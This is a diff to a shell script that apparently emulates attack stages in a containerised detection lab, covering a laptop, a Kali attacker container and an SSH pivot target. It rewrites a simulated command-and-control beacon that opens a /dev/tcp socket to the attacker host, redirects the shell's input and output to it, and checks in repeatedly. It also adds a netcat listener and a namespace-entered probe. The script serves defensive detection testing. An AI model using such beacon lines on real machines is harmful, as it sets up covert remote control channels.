@@ -34,7 +34,8 @@ step() {
 
 KALI_IP=$(ip_on gd-kali gd-attacker)
 SSH_IP=$(ip_on gd-ssh gd-internal)
-alice gd-laptop timeout 3 bash -c "</dev/tcp/$SSH_IP/22" 2>/dev/null \
+# Checked from the VM in the laptop's netns: a laptop-side probe would itself look like a beacon.
+vm sh -c "sudo nsenter -t \$(sudo docker inspect -f '{{.State.Pid}}' gd-laptop) -n nc -z -w 3 $SSH_IP 22" >/dev/null 2>&1 \
   || { echo "[s6] gd-laptop can't reach gd-ssh:22 (run make laptop-up)" >&2; exit 1; }
 echo "[s6] laptop $LAPTOP_IP, attacker $KALI_IP, pivot target gd-ssh $SSH_IP"
 
@@ -69,10 +70,11 @@ MK=$(marker); step credential_access "$MK" s3_creds >/dev/null
 sleep 15
 
 # 4. Command and control: a shell holds a TCP connection to kali and checks in every 5 s for ~40 s.
+#    One redirect up front, no child per tick: one alert per behavior, not one per check-in.
 s4_beacon() {
   kali -d gd-kali sh -c 'timeout 60 nc -l -p 8443 >/dev/null'
   sleep 1
-  alice -d gd-laptop bash -c "exec 3<>/dev/tcp/$KALI_IP/8443; for i in 1 2 3 4 5 6 7 8; do echo beacon >&3; sleep 5; done" "beacon-$1"
+  alice -d gd-laptop bash -c "exec 3<>/dev/tcp/$KALI_IP/8443 1>&3 0<&3; for i in 1 2 3 4 5 6 7 8; do echo beacon; read -r -t 5 _ || true; done" "beacon-$1"
 }
 MK=$(marker); step command_and_control "$MK" s4_beacon "$MK" >/dev/null
 sleep 15
